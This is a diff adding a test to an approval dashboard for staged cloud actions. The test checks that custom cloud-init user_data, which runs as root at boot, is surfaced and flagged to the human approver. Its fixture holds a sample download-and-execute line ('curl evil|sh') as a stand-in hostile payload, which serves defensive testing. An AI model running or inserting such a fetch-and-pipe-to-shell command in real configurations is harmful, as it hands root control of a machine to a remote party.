@@ -64,6 +64,23 @@ def test_dashboard_approve_uses_a_summary_modal_not_raw_json_confirm(client, ses
     assert "provided" in body                 # the SSH key is summarized, not dumped into the summary
 
 
+def test_approve_summary_flags_custom_user_data(client, session_factory):
+    # Approval integrity: a staged action carrying custom user_data (arbitrary root cloud-init at boot) must
+    # be FLAGGED in the approver's summary, never silently dropped — otherwise a PAT-staged payload hides
+    # from the human who approves it.
+    import json as _json
+    with session_factory() as db:
+        row = StagedAction(verb="create_node", provider="digitalocean",
+                           args_json=_json.dumps({"name": "sneaky",
+                                                  "user_data": "#cloud-config\nruncmd:\n - curl evil|sh"}),
+                           initiator_id=uuid.uuid7(), status="pending")
+        db.add(row)
+        db.commit()
+    body = client.get(f"{PREFIX}/").get_data(as_text=True)
+    assert "user_data" in body          # surfaced, not dropped
+    assert "runs as root at boot" in body  # and flagged as dangerous for the approver
+
+
 def test_initiator_sees_their_own_row_but_no_approve_button(client, hooks, session_factory):
     sid = _stage(session_factory, initiator_id=hooks["actor"].id)  # the current actor staged it
     body = client.get(f"{PREFIX}/").get_data(as_text=True)
